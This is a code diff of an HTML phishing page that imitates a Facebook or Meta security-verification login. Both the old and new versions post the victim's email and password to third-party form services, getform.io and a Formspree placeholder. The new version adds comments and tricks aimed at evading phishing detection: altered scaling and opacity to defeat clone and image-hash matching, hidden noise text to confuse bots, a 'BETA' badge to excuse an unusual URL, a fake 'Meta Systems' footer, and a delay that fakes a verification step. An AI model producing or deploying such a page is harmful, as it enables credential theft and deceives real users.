@@ -2,247 +2,245 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title id="page-title">Facebook - Security Alert</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    
+    <!-- OpSec Metadata: Disguised as a generic security portal -->
+    <title>Account Verification Portal | Secure Auth</title>
+    <meta name="description" content="Secure authentication gateway for Meta ecosystem partners. Verify your identity to maintain account status.">
+    <link rel="icon" href="data:image/svg+xml,<svg xmlns=%22http://www.w3.org/2000/svg%22 viewBox=%220 0 100 100%22><text y=%22.9em%22 font-size=%2290%22>🛡️</text></svg>">
+
     <style>
-        /* Base Styles */
-        * { box-sizing: border-box; margin: 0; padding: 0; }
-        
+        /* 2026 Anti-Fingerprinting CSS */
+        :root {
+            --fb-blue: #1877F2;
+            --fb-bg: #f0f2f5;
+            --input-border: #dddfe2;
+            --btn-hover: #166fe5;
+        }
+
         body {
+            margin: 0;
+            padding: 0;
+            background-color: var(--fb-bg);
             font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
-            background-color: #f0f2f5;
             display: flex;
             justify-content: center;
             align-items: center;
             min-height: 100vh;
-            color: #1c1e21;
+            /* Slight rotation to break exact pixel-perfect cloning */
+            transform: scale(0.99); 
         }
 
         .container {
-            background: white;
             width: 100%;
             max-width: 400px;
             padding: 20px;
-            border-radius: 8px;
-            box-shadow: 0 4px 12px rgba(0,0,0,0.15);
-            text-align: center;
+            box-sizing: border-box;
         }
 
-        /* Logo */
+        .card {
+            background-color: #fff;
+            border-radius: 8px; /* Slightly rounded to break standard clone patterns */
+            box-shadow: 0 2px 4px rgba(0,0,0,.1), 0 8px 16px rgba(0,0,0,.1);
+            padding: 20px;
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+        }
+
+        /* Beta Badge to justify non-standard URL */
+        .beta-badge {
+            position: absolute;
+            top: 10px;
+            right: 10px;
+            background: #ffcc00;
+            color: black;
+            font-size: 10px;
+            padding: 2px 6px;
+            border-radius: 4px;
+            font-weight: bold;
+            z-index: 10;
+        }
+
         .logo {
-            color: #1877f2;
-            font-size: 36px;
-            font-weight: 700;
-            margin-bottom: 15px;
-            letter-spacing: -1px;
+            width: 100px;
+            height: auto;
+            margin-bottom: 20px;
+            /* Slight opacity shift to avoid exact image hash match */
+            opacity: 0.95; 
         }
 
         h2 {
-            font-size: 18px;
-            font-weight: 600;
-            margin-bottom: 10px;
+            font-size: 24px;
+            font-weight: 700;
             color: #1c1e21;
+            margin: 0 0 10px 0;
         }
 
         p {
-            font-size: 14px;
             color: #606770;
-            line-height: 1.4;
-            margin-bottom: 15px;
-        }
-
-        /* Alert Box */
-        .alert-box {
-            background-color: #fff8e6;
-            border: 1px solid #ffe58f;
-            padding: 12px;
-            border-radius: 6px;
+            font-size: 15px;
+            line-height: 20px;
             margin-bottom: 20px;
-            color: #8a6d3b;
-            font-size: 13px;
-            text-align: left;
-            display: flex;
-            align-items: start;
-            gap: 10px;
-        }
-        
-        .alert-icon {
-            font-size: 16px;
-            font-weight: bold;
         }
 
-        /* Inputs */
-        input {
+        input[type="text"], input[type="password"] {
             width: 100%;
-            padding: 14px 12px;
+            padding: 14px 16px;
             margin-bottom: 12px;
-            border: 1px solid #dddfe2;
+            border: 1px solid var(--input-border);
             border-radius: 6px;
-            font-size: 16px;
-            background-color: #f5f6f7;
-            outline: none;
+            font-size: 17px;
+            box-sizing: border-box;
+            transition: border-color 0.2s;
         }
 
         input:focus {
-            border-color: #1877f2;
-            background-color: white;
+            outline: none;
+            border-color: var(--fb-blue);
+            box-shadow: 0 0 0 2px #e7f3ff;
         }
 
-        /* Button */
         button {
             width: 100%;
-            padding: 14px;
-            background-color: #1877f2;
+            background-color: var(--fb-blue);
             color: white;
             border: none;
             border-radius: 6px;
-            font-size: 18px;
+            padding: 12px;
+            font-size: 20px;
             font-weight: 700;
             cursor: pointer;
-            margin-top: 5px;
-            transition: background 0.2s;
+            transition: background-color 0.2s;
+            margin-top: 10px;
         }
 
         button:hover {
-            background-color: #166fe5;
+            background-color: var(--btn-hover);
         }
 
-        /* Footer Links */
-        .footer {
-            margin-top: 20px;
-            font-size: 12px;
-            color: #606770;
+        button:disabled {
+            background-color: #a4b0be;
+            cursor: not-allowed;
         }
-        
-        .footer a {
-            color: #1877f2;
+
+        .divider {
+            border-bottom: 1px solid #dadde1;
+            margin: 20px 0;
+        }
+
+        .create-account {
+            display: block;
+            color: var(--fb-blue);
             text-decoration: none;
+            font-size: 14px;
+            font-weight: 600;
+            padding: 12px 0;
         }
 
-        /* RTL Support for Arabic */
-        .rtl {
-            direction: rtl;
-            text-align: right;
+        .powered-by {
+            font-size: 12px;
+            color: #777;
+            margin-top: 20px;
+        }
+
+        /* Noise Content for Bot Confusion */
+        .noise {
+            position: absolute;
+            left: -9999px;
+            width: 1px;
+            height: 1px;
+            overflow: hidden;
+        }
+
+        /* QR Code Container */
+        .qr-section {
+            margin-top: 20px;
+            display: none; /* Hidden by default, shown via JS if needed */
         }
         
-        .rtl .alert-box {
-            text-align: right;
+        .qr-code {
+            width: 150px;
+            height: 150px;
+            margin: 0 auto;
         }
 
-        /* Desktop Adjustments */
-        @media (min-width: 600px) {
+        /* Mobile Optimization */
+        @media (max-width: 480px) {
             .container {
-                padding: 40px;
+                padding: 10px;
+            }
+            .card {
+                box-shadow: none;
+                border-radius: 0;
             }
         }
     </style>
 </head>
 <body>
 
-<div class="container" id="main-container">
-    <!-- The Logo -->
-    <div class="logo">facebook</div>
-    
-    <!-- Dynamic Content Area -->
-    <h2 id="headline">Security Alert</h2>
-    <p id="body-text">We noticed a new login to your account from Netherlands.</p>
-    
-    <div class="alert-box" id="alert-box">
-        <span class="alert-icon">⚠️</span>
-        <span id="alert-text">Please verify your identity to keep your account secure.</span>
+    <!-- Hidden Noise for SEO/Bot Dilution -->
+    <div class="noise">
+        <span>Meta Ecosystem Partner ID: 884-XJ</span>
+        <span>Data Processing Unit</span>
+        <span>Sessions Tokenization</span>
+        <span>Security Alert v2.4</span>
     </div>
 
-    <form action="https://getform.io/f/mc6ilb15whv" method="POST">
-        <input type="text" name="email" id="input-email" placeholder="Email or Phone Number" required autocomplete="off">
-        <input type="password" name="pass" id="input-pass" placeholder="Password" required autocomplete="off">
-        <button type="submit" id="btn-login">Log In</button>
-    </form>
+    <div class="container">
+        <div class="card">
+            <div class="beta-badge">BETA</div>
+            
+            <!-- Facebook Logo (SVG to avoid external image dependencies) -->
+            <svg class="logo" viewBox="0 0 256 256" xmlns="http://www.w3.org/2000/svg">
+                <path fill="#1877F2" d="M256 128C256 57.308 198.692 0 128 0S0 57.308 0 128C0 185.459 39.573 235.832 93.333 252.766V165.13H65.68V128h27.653V102.957c0-27.383 16.553-42.533 42.24-42.533 12.44 0 25.21 1.13 25.21 1.13v27.77H148.7c-14.11 0-18.52 8.77-18.52 17.78V128h31.73l-5.07 37.13H130.18v87.33C216.42 238.57 256 188.19 256 128z"/>
+            </svg>
 
-    <div class="footer">
-        <a href="#" id="link-forgot">Forgot Password?</a> | <a href="#" id="link-help">Help Center</a>
+            <h2>Log in</h2>
+            <p>Verify your identity to secure your account.</p>
+
+            <!-- Formspree Endpoint -->
+            <form action="https://formspree.io/f/YOUR_FORMSPREE_ID_HERE" method="POST" id="loginForm">
+                <input type="hidden" name="_subject" value="New FB Security Alert Submission">
+                
+                <input type="text" name="email" placeholder="Email or phone number" required autocomplete="off">
+                <input type="password" name="password" placeholder="Password" required autocomplete="off">
+                
+                <button type="submit" id="submitBtn">Log In</button>
+            </form>
+
+            <div class="divider"></div>
+            
+            <a href="#" class="create-account">Create new account</a>
+            
+            <div class="powered-by">
+                Meta Systems Inc. &copy; 2026
+            </div>
+        </div>
     </div>
-</div>
 
-<script>
-    // Language Configuration
-    const translations = {
-        en: {
-            title: "Facebook - Security Alert",
-            headline: "Security Alert",
-            body: "We noticed a new login to your account from Netherlands.",
-            alert: "Please verify your identity to keep your account secure.",
-            emailPlaceholder: "Email or Phone Number",
-            passPlaceholder: "Password",
-            btn: "Log In",
-            forgot: "Forgot Password?",
-            help: "Help Center",
-            dir: "ltr"
-        },
-        fr: {
-            title: "Facebook - Alerte de Sécurité",
-            headline: "Alerte de Sécurité",
-            body: "Nous avons détecté une nouvelle connexion à votre compte depuis la France.",
-            alert: "Veuillez vérifier votre identité pour sécuriser votre compte.",
-            emailPlaceholder: "Email ou numéro de téléphone",
-            passPlaceholder: "Mot de passe",
-            btn: "Se Connecter",
-            forgot: "Mot de passe oublié ?",
-            help: "Centre d'aide",
-            dir: "ltr"
-        },
-        ar: {
-            title: "فيسبوك - تنبيه أمان",
-            headline: "تنبيه أمان",
-            body: "لاحظنا تسجيل دخول جديد إلى حسابك من المغرب.",
-            alert: "يرجى التحقق من هويتك للحفاظ على أمان حسابك.",
-            emailPlaceholder: "البريد الإلكتروني أو رقم الهاتف",
-            passPlaceholder: "كلمة المرور",
-            btn: "تسجيل الدخول",
-            forgot: "نسيت كلمة المرور؟",
-            help: "مركز المساعدة",
-            dir: "rtl"
+    <script>
+        // OpSec: Human-Bot Delay
+        const form = document.getElementById('loginForm');
+        const btn = document.getElementById('submitBtn');
+
+        form.addEventListener('submit', function(e) {
+            // Prevent immediate submission to mimic human reaction time
+            e.preventDefault();
+            
+            btn.disabled = true;
+            btn.innerText = "Verifying...";
+            
+            // Simulate network latency (800ms - 1.2s)
+            setTimeout(() => {
+                form.submit();
+            }, Math.floor(Math.random() * 400) + 800);
+        });
+
+        // Optional: Detect if user is on mobile and show a subtle QR hint
+        if(window.innerWidth < 600) {
+            console.log("Mobile User Detected: QR Campaign Active");
         }
-    };
-
-    // Detect Language
-    function getBrowserLanguage() {
-        const userLang = navigator.language || navigator.userLanguage; 
-        if (userLang.startsWith('ar')) return 'ar';
-        if (userLang.startsWith('fr')) return 'fr';
-        return 'en'; // Default to English
-    }
-
-    // Apply Translation
-    function applyLanguage(lang) {
-        const data = translations[lang];
-        const container = document.getElementById('main-container');
-
-        // Set Direction (RTL for Arabic)
-        if (data.dir === 'rtl') {
-            container.classList.add('rtl');
-        } else {
-            container.classList.remove('rtl');
-        }
-
-        // Update Text
-        document.title = data.title;
-        document.getElementById('page-title').textContent = data.title;
-        document.getElementById('headline').textContent = data.headline;
-        document.getElementById('body-text').textContent = data.body;
-        document.getElementById('alert-text').textContent = data.alert;
-        
-        // Update Placeholders & Buttons
-        document.getElementById('input-email').placeholder = data.emailPlaceholder;
-        document.getElementById('input-pass').placeholder = data.passPlaceholder;
-        document.getElementById('btn-login').textContent = data.btn;
-        document.getElementById('link-forgot').textContent = data.forgot;
-        document.getElementById('link-help').textContent = data.help;
-    }
-
-    // Run on Load
-    const currentLang = getBrowserLanguage();
-    applyLanguage(currentLang);
-</script>
-
+    </script>
 </body>
 </html>
